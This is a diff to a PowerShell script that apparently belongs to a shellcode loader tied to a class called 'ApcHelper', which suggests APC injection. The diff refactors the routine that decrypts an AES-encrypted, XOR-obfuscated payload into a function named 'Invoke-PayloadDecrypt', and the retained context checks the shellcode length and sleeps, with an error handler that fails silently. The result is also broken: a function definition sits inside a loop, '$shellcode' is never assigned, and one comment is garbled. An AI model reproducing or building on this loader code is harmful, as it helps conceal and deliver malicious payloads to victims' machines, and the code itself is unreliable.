@@ -101,17 +101,58 @@ public class ApcHelper {
             continue
         }
 
-        $key = [Text.Encoding]::UTF8.GetBytes($aesPassword.PadRight(32, "X").Substring(0,32))
-        $iv = $enc[0..15]
-        $cipher = $enc[16..($enc.Length - 1)]
-        $aes = [System.Security.Cryptography.Aes]::Create()
-        $aes.Key = $key
-        $aes.IV = $iv
-        $aes.Mode = 'CBC'
-        $aes.Padding = 'PKCS7'
-        $decryptor = $aes.CreateDecryptor()
-        $xored = $decryptor.TransformFinalBlock($cipher, 0, $cipher.Length)
-        [byte[]]$shellcode = foreach ($b in $xored) { $b -bxor $xorKey }
+function Invoke-PayloadDecrypt {
+    [CmdletBinding()]
+    param(
+        [Parameter(Mandatory)]
+        [string] $Password,
+
+        [Parameter(Mandatory)]
+        [byte[]] $Blob,
+
+        [Parameter(Mandatory)]
+        [byte[]] $XorKey
+    )
+
+    begin {
+        $KeyLength  = 32
+        $IvLength   = 16
+    }
+
+    process {
+        # Fixed-width key material
+        $keyBytes   = [Text.Encoding]::UTF8.GetBytes(
+            $Password.PadRight($KeyLength, 'X').Substring(0, $KeyLength)
+        )
+
+        # Split blob: [IV][ciphertext]
+        $iv         = $Blob[0..($IvLength - 1)]
+        $cipherText = $Blob[$IvLength..($Blob.Length - 1)]
+
+        $aes = [Security.Cryptography.Aes]::Create()
+        try {
+            $aes.Key     = $keyBytes
+            $aes.IV      = $iv
+            $aes.Mode    = [Security.Cryptography.CipherMode]::CBC
+            $aes.Padding = [Security.Cryptography.PaddingMode]::PKCS7
+
+            $decryptor  = $aes.CreateDecryptor()
+            $plainBytes = $decryptor.TransformFinalBlock($cipherText, 0, $cipherText.Length)
+        }
+        finally {
+            if ($decryptor) { $decryptor.Dispose() }
+            $aes.Dispose()
+            [Array]::Clear($keyBytes, 0, $keyBytes.Length)
+        }
+
+        # Static XOR pass
+        for ($i = 0; $i -lt $plainBytes.Length; $i++) {
+            $plainBytes[$i] = $plainBytes[$i] -bxor $XorKey[$i % $XorKey.Length]
+        }
+
+        return ,$plainBytes
+    }
+}
 
         if (-not $shellcode -or $shellcode.Length -lt 200) {
             Start-Sleep -Seconds 60
@@ -162,7 +203,7 @@ public class ApcHelper {
         }
 
     } catch {
-        # Silent fail 鈥?no crash dialogs, just log
+        # Silent fail éˆ¥?no crash dialogs, just log
         Write-Host "Error: $_" -ForegroundColor Red
     }
 
